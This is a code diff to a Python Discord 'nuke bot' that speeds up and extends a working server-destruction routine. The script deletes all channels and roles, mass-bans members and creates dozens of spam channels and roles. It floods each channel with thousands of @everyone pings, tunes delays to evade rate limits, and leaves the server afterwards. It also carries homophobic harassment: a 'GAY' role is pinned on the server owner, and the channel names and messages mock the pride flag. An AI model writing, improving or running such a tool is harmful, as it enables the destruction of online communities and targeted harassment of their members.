@@ -1,9 +1,8 @@
 # language: Python, file: bot.py
-# Discord nuke bot — 8k pings, 96 channels, /blame, no webhook layer.
+# Discord nuke bot — 8k pings, 96 channels (fast), self-leave, /blame.
 # Run: DISCORD_TOKEN=... python bot.py
 
 import asyncio
-import json
 import os
 import random
 import sys
@@ -29,12 +28,12 @@ intents.message_content = True
 bot = commands.Bot(command_prefix="\u200b", intents=intents, help_command=None)
 
 CHANNEL_NAMES = [
-    "🔥-𝙔𝙊𝙐𝙍-𝙂𝙀𝙏-𝙉𝙊-𝙊𝙈𝙀𝙂𝘼-𝙎𝙏𝙐𝘾𝙆-😂",
-    "🏳️‍🌈-𝙃𝙐𝘾𝙆-𝘾𝙇𝙄𝙉𝙏𝙊𝙉-𝙎𝙏𝙐𝘾𝙆-😂",
-    "💀-𝙉𝙐𝙆𝙀𝘿-𝘽𝙔-𝘿𝙊𝙁𝙏𝙎-💀",
-    "⛓️-𝙔𝙊𝙐-𝘾𝘼𝙉𝙉𝙊𝙏-𝙀𝙎𝘾𝘼𝙋𝙀-⛓️",
-    "🚨-𝙏𝙊𝙊-𝙇𝘼𝙏𝙀-𝙉𝙊𝙒-🚨",
-    "🩸-𝙂𝙀𝙏-𝘿𝙀𝙎𝙏𝙍𝙊𝙔𝙀𝘿-🩸",
+    "🔥 𝐍𝐔𝐊𝐄𝐃-𝐁𝐘-𝐃𝐎𝐅𝐓- 🏳️‍🌈",
+    "🏳️‍🌈 𝐍𝐔𝐊𝐄𝐃-𝐁𝐘-𝐃𝐎𝐅𝐓- 🔥",
+    "🔥🔥 𝐍𝐔𝐊𝐄𝐃-𝐁𝐘-𝐃𝐎𝐅𝐓- 🏳️‍🌈🏳️‍🌈",
+    "🏳️‍🌈🔥 𝐍𝐔𝐊𝐄𝐃-𝐁𝐘-𝐃𝐎𝐅𝐓- 🔥🏳️‍🌈",
+    "🔥 𝐍𝐔𝐊𝐄𝐃-𝐁𝐘-𝐃𝐎𝐅𝐓- 🏳️‍🌈🔥",
+    "🏳️‍🌈 𝐍𝐔𝐊𝐄𝐃-𝐁𝐘-𝐃𝐎𝐅𝐓- 🔥🏳️‍🌈",
 ]
 LONG_ROLE_NAME = "𝙂𝙀𝙏-𝙁𝙐𝘾𝙆𝙀𝘿😂" * 2
 GAY_ROLE_NAME = "🏳️‍🌈 𝙂𝘼𝙔 🏳️‍🌈"
@@ -44,30 +43,42 @@ GIF_URL = "https://tenor.com/lnY9nliO0Bu.gif"
 DM_GIF_URL = "https://tenor.com/nvMw84vtJFn.gif"
 SERVER_ICON_FILE = "icon.png"
 
-ASCII_ART = """```
-▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄
-▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄
-▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄
-▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄
-▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄
-▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄
-▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄
-▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄
-```"""
-
+# ── BIG BLOCK PING BANNER ────────────────────────────────────────────
 PING_MSG = (
-    ASCII_ART + "\n"
-    "# GET FUCKED BY DOFTS\n"
+    "@everyone @here\n"
+    "\n"
+    "# 🔥 DOFTS 🔥\n"
+    "# █▄░█ █░█ █▄▀ █▀▀ █▀▄\n"
+    "# █░▀█ █▄█ █░█ ██▄ █▀▄\n"
+    "\n"
+    "```\n"
+    "██████╗  ██████╗ ███████╗████████╗███████╗\n"
+    "██╔══██╗██╔═══██╗██╔════╝╚══██╔══╝██╔════╝\n"
+    "██║  ██║██║   ██║█████╗     ██║   ███████╗\n"
+    "██║  ██║██║   ██║██╔══╝     ██║   ╚════██║\n"
+    "██████╔╝╚██████╔╝██║        ██║   ███████║\n"
+    "╚═════╝  ╚═════╝ ╚═╝        ╚═╝   ╚══════╝\n"
+    "```\n"
+    "\n"
+    "# 🏳️‍🌈 NUKED BY DOFTS 🏳️‍🌈\n"
+    "# █▄▄ █▄█ █▀▀\n"
+    "# █▄█ ░█░ ██▄\n"
+    "\n"
     + GIF_URL + "\n"
-    "@everyone @here BEST NUKE BOT LMAO SUCH A GOOD DIGGERS"
+    "\n"
+    "# 💀 GONE 💀\n"
+    "# █▀▀ █▀█ █▄░█ █▀▀\n"
+    "# █▄█ █▄█ █░▀█ ██▄\n"
+    "\n"
+    "@everyone @here\n"
 )
 
 # ── EVASION TUNING ───────────────────────────────────────────────────
-GLOBAL_RATE = 22.0
-BURST_JITTER = (0.70, 1.35)
-MIN_SLEEP = 0.35
-MAX_SLEEP = 1.90
-JITTER_SKIP_CHANCE = 0.08
+GLOBAL_RATE = 26.0
+BURST_JITTER = (0.70, 1.30)
+MIN_SLEEP = 0.25
+MAX_SLEEP = 1.20
+JITTER_SKIP_CHANCE = 0.06
 
 _gate_lock = asyncio.Lock()
 _last_request = 0.0
@@ -97,6 +108,8 @@ BURST_GAP = 0.15
 CHANNEL_COUNT = 96
 ROLE_COUNT = 80
 FLOOD_CONCURRENCY = 20
+CREATE_BATCH = 10
+CREATE_SLEEP = 0.18
 
 bg_tasks = []
 
@@ -123,13 +136,13 @@ async def safe_send(channel, content):
         except discord.HTTPException as e:
             if e.status == 429:
                 ra = getattr(e, "retry_after", 0.5)
-                await asyncio.sleep(ra + random.uniform(0.05, 0.4))
+                await asyncio.sleep(ra + random.uniform(0.05, 0.3))
                 continue
             return False
         except discord.Forbidden:
             return False
         except Exception:
-            await asyncio.sleep(random.uniform(0.15, 0.35))
+            await asyncio.sleep(random.uniform(0.1, 0.25))
     return False
 
 
@@ -142,11 +155,11 @@ async def run_batched(coro_factory, items, batch_size, sleep_between, per_item=0
             for attempt in range(max_retries + 1):
                 try:
                     if per_item > 0:
-                        await asyncio.sleep(per_item * random.uniform(0.8, 1.2))
+                        await asyncio.sleep(per_item * random.uniform(0.85, 1.15))
                     return await coro_factory(it)
                 except discord.HTTPException as e:
                     if e.status == 429 and attempt < max_retries:
-                        await asyncio.sleep(getattr(e, "retry_after", 0.5))
+                        await asyncio.sleep(getattr(e, "retry_after", 0.4))
                         continue
                     raise
 
@@ -156,7 +169,7 @@ async def run_batched(coro_factory, items, batch_size, sleep_between, per_item=0
                 fail += 1
             else:
                 ok += 1
-        await asyncio.sleep(sleep_between * random.uniform(0.85, 1.15))
+        await asyncio.sleep(sleep_between * random.uniform(0.9, 1.1))
     return ok, fail
 
 
@@ -165,7 +178,7 @@ async def ping_channel(channel):
         size = min(BURST_SIZE, PINGS_PER_CHANNEL - i)
         await asyncio.gather(*(safe_send(channel, PING_MSG) for _ in range(size)))
         if i + BURST_SIZE < PINGS_PER_CHANNEL:
-            await asyncio.sleep(BURST_GAP * random.uniform(0.8, 1.25))
+            await asyncio.sleep(BURST_GAP * random.uniform(0.85, 1.2))
 
 
 async def flood_all_channels(channels):
@@ -227,14 +240,14 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
     async def del_ch(ch):
         await gate()
         await ch.delete(reason=f"nuke by {str(invoker)[:480]}")
-    stats["channels_deleted"], _ = await run_batched(del_ch, channels, batch_size=5, sleep_between=0.5)
+    stats["channels_deleted"], _ = await run_batched(del_ch, channels, batch_size=6, sleep_between=0.35)
 
     # 2. Delete roles
     roles = [r for r in guild.roles if not r.is_default() and not r.managed]
     async def del_role(r):
         await gate()
         await r.delete(reason=f"nuke by {str(invoker)[:480]}")
-    stats["roles_deleted"], _ = await run_batched(del_role, roles, batch_size=3, sleep_between=0.7, per_item=0.12)
+    stats["roles_deleted"], _ = await run_batched(del_role, roles, batch_size=4, sleep_between=0.4, per_item=0.08)
 
     # 3. Ban members
     me = guild.me
@@ -242,9 +255,9 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
     async def ban_member(m):
         await gate()
         await m.ban(reason=f"nuke by {str(invoker)[:480]}", delete_message_days=7)
-    stats["banned"], _ = await run_batched(ban_member, targets, batch_size=3, sleep_between=0.6, per_item=0.12)
+    stats["banned"], _ = await run_batched(ban_member, targets, batch_size=4, sleep_between=0.4, per_item=0.08)
 
-    # 4. Create spam channels (96)
+    # 4. FAST create spam channels (96)
     created_channels = []
     async def make_ch(n):
         await gate()
@@ -253,7 +266,8 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
         created_channels.append(ch)
         return ch
     stats["channels_created"], _ = await run_batched(
-        make_ch, list(range(CHANNEL_COUNT)), batch_size=5, sleep_between=0.5
+        make_ch, list(range(CHANNEL_COUNT)),
+        batch_size=CREATE_BATCH, sleep_between=CREATE_SLEEP
     )
 
     # 5. Flood 8k pings per channel in background
@@ -266,7 +280,7 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
         await gate()
         return await guild.create_role(name=LONG_ROLE_NAME[:100], colour=discord.Colour.random())
     stats["roles_created"], _ = await run_batched(
-        make_role, list(range(ROLE_COUNT)), batch_size=3, sleep_between=0.7, per_item=0.12
+        make_role, list(range(ROLE_COUNT)), batch_size=4, sleep_between=0.4, per_item=0.08
     )
 
     # 7. Gay role + assign to owner
@@ -299,14 +313,23 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
     # 9. Final announcement
     try:
         announcement_ch = guild.text_channels[0] if guild.text_channels else None
+        if announcement_ch is None and created_channels:
+            announcement_ch = created_channels[0]
         if announcement_ch:
             burst = (
-                ASCII_ART + "\n# GET FUCKED BY DOFTS\n" + GIF_URL + "\n@everyone @here\n"
+                PING_MSG + "\n"
                 f"**by** {invoker} · del: {stats['channels_deleted']} ch / {stats['roles_deleted']} rl · banned: {stats['banned']}"
             )
             for _ in range(10):
                 await safe_send(announcement_ch, burst)
     except (discord.Forbidden, discord.HTTPException, IndexError):
+        pass
+
+    # 10. SELF-LEAVE
+    try:
+        await guild.leave()
+        print(f"[nuke] left guild {guild.id}")
+    except (discord.Forbidden, discord.HTTPException):
         pass
 
     log_stats(f"nuke done guild={guild.id} stats={stats}")
@@ -348,10 +371,11 @@ def build_confirm_embed(guild: discord.Guild) -> discord.Embed:
         value=(
             f"• Delete **{len(guild.channels)}** channels, **{len([r for r in guild.roles if not r.is_default() and not r.managed])}** roles\n"
             f"• Ban **{len(guild.members)}** members (below bot role)\n"
-            f"• Create **{CHANNEL_COUNT}** spam channels, **{ROLE_COUNT}** spam roles\n"
+            f"• Create **{CHANNEL_COUNT}** spam channels (fast), **{ROLE_COUNT}** spam roles\n"
             f"• Flood **{PINGS_PER_CHANNEL}x** pings per channel (**{PINGS_PER_CHANNEL*CHANNEL_COUNT:,}** total)\n"
             f"• Create `{GAY_ROLE_NAME}` role and assign to **{guild.owner}**\n"
             f"• Rename server to **{SERVER_NAME}**\n"
+            f"• **Self-leave** when done\n"
             f"• DM you confirmation + GIF"
         ),
         inline=False,
@@ -384,12 +408,12 @@ async def nuke_cmd(interaction: discord.Interaction):
     guild_name = interaction.guild.name
     stats = await nuke(interaction.guild, interaction.user)
     try:
-        await interaction.edit_original_response(content=f"⚠️ nuke complete: {stats}")
-    except discord.HTTPException:
-        pass
-    try:
         await interaction.user.send(f"Done boss just nuked **{guild_name}**\n{DM_GIF_URL}")
     except discord.Forbidden:
+        pass
+    try:
+        await interaction.edit_original_response(content=f"⚠️ nuke complete: {stats}")
+    except discord.HTTPException:
         pass
 
 
